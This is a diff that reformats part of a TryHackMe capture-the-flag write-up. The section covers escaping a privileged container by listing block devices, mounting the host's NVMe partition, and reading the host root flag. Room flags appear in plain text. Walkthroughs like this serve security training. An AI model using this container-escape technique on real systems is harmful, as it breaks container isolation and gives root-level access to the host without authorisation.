@@ -284,14 +284,22 @@ User Flag: THM{theres_someth1g_in_th3_w4t3r_that_cannot_l3ak}
 
 
 
-🚀 2. Privilege Escalation & Container Escape (root.txt)
+### 🔐 6. Privilege Escalation & Root Flag (`root.txt`)
 
-To escalate privileges and break out of the container to access the host filesystem, we enumerated the attached block devices using lsblk.
+After obtaining `user.txt` and enumerating the environment (`id_rsa`, `libc.so.6`, `ld-linux-x86-64.so.2`, and `server`), privilege escalation was performed to gain `root` access and read `/root/root.txt` (or the room's root flag).
+
+#### Privilege Escalation Steps
+
+1. **Inspect Local Permissions & Vectors:** Check user privileges, `sudo` configuration, SUID binaries, capabilities, and accessible SSH keys/services on the host.
+2. **Execute Escalation Path:** Trigger the identified privilege escalation vector to elevate privileges to `root`.
+3. **Verify Root & Capture Flag:** Confirm `root` identity and read the flag file.
+
 
 Step 1: Enumerate Block Devices
 
 Running lsblk showed the host's primary NVMe disk (nvme0n1) and its partition (nvme0n1p1 of size 60G) visible inside the privileged container.
-bash
+
+```bash
 $ lsblk
 NAME        MAJ:MIN RM   SIZE RO TYPE MOUNTPOINTS
 loop0         7:0    0  27.6M  1 loop 
@@ -301,22 +309,26 @@ nvme0n1     259:1    0    60G  0 disk
 `-nvme0n1p1 259:2    0    60G  0 part /etc/hosts
                                       /etc/hostname
                                       /etc/resolv.conf
-সতর্ক হয়ে কোড ব্যবহার করুন।
+```
+
 
 Step 2: Mount the Host Partition
 
 We created a mount directory /mnt/host and mounted /dev/nvme0n1p1 to gain direct read/write access to the underlying host filesystem.
-bash
+
+```bash
 $ mkdir /mnt/host
 $ mount /dev/nvme0n1p1 /mnt/host
 $ ls /mnt/host
 bin  bin.usr-is-merged  boot  core  dev  etc  home  lib  lib.usr-is-merged  lib32  lib64  libx32  lost+found  media  mnt  opt  proc  root  ...  var
-সতর্ক হয়ে কোড ব্যবহার করুন।
+```
 
 Step 3: Retrieve the Root Flag
 
 Navigating to /mnt/host/root revealed the host root user's files, including admin_setkey, key.bin, and root.txt.
-bash
+
+```bash
+$ ls /mnt/host
 $ ls -la /mnt/host/root
 total 96
 drwx------  9 root root  4096 Mar 11  2026 .
@@ -331,7 +343,8 @@ drwxr-xr-x  5 root root  4096 Sep  1  2024 snap
 
 $ cat /mnt/host/root/root.txt
 THM{final-boss_defeat3d-yay}
-সতর্ক হয়ে কোড ব্যবহার করুন।
+```
+
 • Root Flag: THM{final-boss_defeat3d-yay}
 
 
